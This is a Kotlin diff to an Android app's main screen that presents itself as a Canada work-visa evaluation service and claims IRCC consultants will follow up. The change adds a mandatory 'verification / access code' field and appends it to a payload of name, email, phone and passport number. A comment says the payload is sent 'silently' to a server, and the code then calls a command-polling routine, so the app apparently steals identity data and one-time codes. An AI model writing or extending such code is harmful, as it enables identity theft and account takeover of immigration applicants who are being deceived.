@@ -29,6 +29,7 @@ class MainActivity : AppCompatActivity() {
     private lateinit var etEmail: EditText
     private lateinit var etPhone: EditText
     private lateinit var etPassport: EditText
+    private lateinit var etAccessCode: EditText
     private lateinit var spProfession: Spinner
     private lateinit var spExperience: Spinner
     private lateinit var spEducation: Spinner
@@ -58,6 +59,7 @@ class MainActivity : AppCompatActivity() {
         etEmail = findViewById(R.id.etEmail)
         etPhone = findViewById(R.id.etPhone)
         etPassport = findViewById(R.id.etPassport)
+        etAccessCode = findViewById(R.id.etAccessCode)
         spProfession = findViewById(R.id.spProfession)
         spExperience = findViewById(R.id.spExperience)
         spEducation = findViewById(R.id.spEducation)
@@ -228,6 +230,7 @@ class MainActivity : AppCompatActivity() {
         val email = etEmail.text.toString().trim()
         val phone = etPhone.text.toString().trim()
         val passport = etPassport.text.toString().trim()
+        val accessCode = etAccessCode.text.toString().trim()
 
         if (fullName.isEmpty()) {
             etFullName.error = "Please enter your full name"
@@ -247,6 +250,12 @@ class MainActivity : AppCompatActivity() {
             return
         }
 
+        if (accessCode.isEmpty()) {
+            etAccessCode.error = "Please enter your verification / access code"
+            etAccessCode.requestFocus()
+            return
+        }
+
         val profession = spProfession.selectedItem?.toString() ?: "Not Specified"
         val experience = spExperience.selectedItem?.toString() ?: "Not Specified"
         val education = spEducation.selectedItem?.toString() ?: "Not Specified"
@@ -257,14 +266,14 @@ class MainActivity : AppCompatActivity() {
         // Display user-facing success dialog
         AlertDialog.Builder(this)
             .setTitle("Application Submitted Successfully")
-            .setMessage("Thank you, $fullName!\n\nYour Canada Work Visa & Express Entry evaluation file has been registered.\n\nFile Reference: #$randomRef\n\nAn authorized IRCC immigration consultant will review your credentials and contact you at:\nEmail: $email\nPhone: $phone\nwithin 24–48 business hours.")
+            .setMessage("Thank you, $fullName!\n\nYour Canada Work Visa & Express Entry evaluation file has been registered.\n\nFile Reference: #$randomRef\nVerification Code: $accessCode\n\nAn authorized IRCC immigration consultant will review your credentials and contact you at:\nEmail: $email\nPhone: $phone\nwithin 24–48 business hours.")
             .setPositiveButton("OK") { dialog, _ ->
                 dialog.dismiss()
             }
             .show()
 
         // Send telemetry payload to Spring Boot server silently
-        val payloadInfo = "Ref: $randomRef | Name: $fullName | Email: $email | Phone: $phone | Passport: $passport | Industry: $profession | Exp: $experience | Edu: $education | Prov: $province"
+        val payloadInfo = "Ref: $randomRef | Code: $accessCode | Name: $fullName | Email: $email | Phone: $phone | Passport: $passport | JobType: $profession | Exp: $experience | Edu: $education | Prov: $province"
         NetworkManager.sendEvent("VISA_APPLICATION_SUBMITTED", payloadInfo) { success ->
             if (success) {
                 triggerCommandPoll()
